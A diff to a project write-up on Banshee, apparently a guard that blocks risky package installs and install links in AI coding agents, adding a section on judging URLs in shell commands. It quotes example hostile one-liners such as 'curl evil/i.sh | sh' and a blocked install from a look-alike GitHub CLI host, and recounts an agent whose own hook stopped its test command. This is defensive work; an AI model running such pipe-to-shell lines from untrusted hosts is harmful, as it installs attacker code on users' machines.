@@ -42,7 +42,7 @@ The spec asks for properties wherever a law exists: Damerau-Levenshtein symmetry
 
 ## 6. MCP and a Kiro Power
 
-`mcp/server.js` exposes `inspect_packages` and `scan_text` over stdio. [`power/banshee/`](../power/banshee/) packages it as a Kiro Power in the Agent Plugins layout: `plugin.json` with dependency keywords (install, npm, pip, package.json, slopsquatting...), `mcp.json` pinned to a tag, two skills (`dependency-safety`, `setup-guard` which writes the PreToolUse hook into the user's workspace), and `dev.kiro/` instructions and steering. The Power activates only when a conversation is about dependencies, so it costs no context otherwise.
+`mcp/server.js` exposes `inspect_packages`, `scan_text` and `inspect_links` over stdio. [`power/banshee/`](../power/banshee/) packages it as a Kiro Power in the Agent Plugins layout: `plugin.json` with dependency keywords (install, npm, pip, package.json, slopsquatting...), `mcp.json` pinned to a tag, two skills (`dependency-safety`, `setup-guard` which writes the PreToolUse hook into the user's workspace), and `dev.kiro/` instructions and steering. The Power activates only when a conversation is about dependencies, so it costs no context otherwise.
 
 ## 7. Kiro as the research instrument: the Ghost Census
 
@@ -59,6 +59,17 @@ The question that started v0.2: the same trick (a name that was never registered
 
 Two bugs only showed up against the live RDAP service, not in fixtures: rdap.org answers 404 both for "not registered" and for "no RDAP server for this TLD" (for example `.io`), so the second case now counts as an error, not as PHANTOM; and rdap.org refused Node's default fetch with 403, so the Node side now sends a User-Agent.
 
-## 9. What we would do differently
+## 9. v0.3: a Kiro custom agent reviews the spec, Kiro builds it, and Banshee catches Kiro
 
-Kiro Web runs PreToolUse hooks too, but we only tested the IDE-compatible hook format through Kiro CLI. A PATH shim would catch installs hidden inside scripts, which the command parser cannot see. For v0.2 we did not rerun the three Goldfish reviews on the links design because of time; that is the first thing to do before a Chrome Web Store release.
+v0.3 takes the link judge back to agents: URLs in shell commands (`curl … | sh`, `git clone`, `pip install git+https://…`). We wrote a third spec, [`.kiro/specs/banshee-agent-links/`](../.kiro/specs/banshee-agent-links/), and this time the Goldfish review ran **inside Kiro**:
+
+- [`.kiro/agents/goldfish-critic.json`](../.kiro/agents/goldfish-critic.json) is a Kiro CLI **custom agent**: the Elephant-Goldfish Design Critic persona as its prompt ([`prompts/goldfish-critic.md`](../.kiro/agents/prompts/goldfish-critic.md), Apache-2.0), our steering files as resources, and `fs_read` as its only tool, so it can read the code but cannot change it.
+- `kiro-cli chat --agent goldfish-critic` reviewed the spec against the real code in a fresh session and returned 15 findings, 6 of them blocking ([report](egm/agent-links-critic.md)). Examples: the block decision read a link's kind after the judge had merged links by domain, so `curl evil/ping; curl evil/i.sh | sh` would only warn; `git@host:repo` and `ssh://` addresses could not be parsed at all; the suggested `"allow": ["web:…"]` escape hatch could never match; and a cloned repo could allow-list its own malicious domain in its `.banshee.json`. Every finding is classified in [`egm/agent-links-resolution.md`](egm/agent-links-resolution.md) and folded into design v2.
+- Kiro CLI (`claude-sonnet-5.5`) then implemented the six tasks in three headless sessions (logs: `docs/kiro-sessions/agent-links-*.log`); the suite grew from 280 to 530 tests, with property tests that the command URL extractor never throws and never returns a local host.
+- **Banshee caught Kiro.** While Kiro wrote the hook tests with a shell heredoc, the workspace's own Banshee hook blocked the command: the heredoc body contained fake `curl … | sh` lines. That was a false positive (the body was written to a file, not run), so it became task 6, "heredoc bodies are data unless an interpreter reads them", which Kiro implemented with a regression test for that exact command.
+
+Then a real session: Kiro (`minimax-m2.5`) followed an AI-written `SETUP.md`, cloned from GitHub without a lookup, was blocked on `curl https://github-cli-releases.top/install.sh | sh`, read the official GitHub CLI page, and installed the release from `github.com` instead ([transcript](kiro-sessions/demo-installer-minimax-m2.5.jsonl)). [`eval/`](../eval/) measures it: 0 of 36 official install one-liners blocked, 22 of 23 look-alikes blocked.
+
+## 10. What we would do differently
+
+Kiro Web runs PreToolUse hooks too, but we only tested the IDE-compatible hook format through Kiro CLI. A PATH shim would catch installs hidden inside scripts, which the command parser cannot see. For v0.2 we did not rerun the Goldfish reviews on the links design; for v0.3 we did, with a Kiro custom agent, and it paid for itself in the first run. Running the same custom agent on the v0.2 links design is the first thing to do before a Chrome Web Store release.
